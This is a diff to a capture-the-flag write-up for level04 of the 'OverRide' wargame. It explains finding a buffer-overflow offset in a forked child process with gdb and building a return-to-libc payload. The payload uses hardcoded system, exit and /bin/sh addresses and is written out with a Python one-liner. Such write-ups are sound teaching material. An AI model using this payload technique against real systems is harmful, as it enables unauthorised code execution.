@@ -40,9 +40,14 @@ int __cdecl main(int argc, const char **argv, const char **envp)
 }
 ```
 
-Looking at the source code, it looks like we can overflow the buffer `s` and overwrite the return address. However this overflow happens on the child process
+Looking at the source code, it looks like we can overflow the buffer `s` and overwrite the return address. However this overflow happens on the child process so we will have to find the return offset on the child process. To do this we use run `set follow-fork-mode child` so gdb will follow child instead of main process and then use pattern generator to see where it crashes. And the offset is at `156`.
 
-In order to do so we need a few addresses to build our payload. First the offset of our buffer, which we can get by using a pattern-generator. With that we know the offset is 80. Next we need the address of system, exit and our /bin/sh.
+We will be doing return2libc. We need the address of `system`, `/bin/sh` and `exit`. Which is same address as in level01 because we're linking to same libc. With these we should be able to build the payload as follow and execute.
+
+payload: [filling the buffer] + [system] + [exit] + [/bin/sh]
+system: 0xf7e6aed0
+exit: 0xf7e5eb70
+/bin/sh: 0xf7f897ec
 
 ```shell
 level04@OverRide:~$ python -c 'print "A"*156 + "\xd0\xae\xe6\xf7" + "\x70\xeb\xe5\xf7" + "\xec\x97\xf8\xf7"' > /tmp/payload
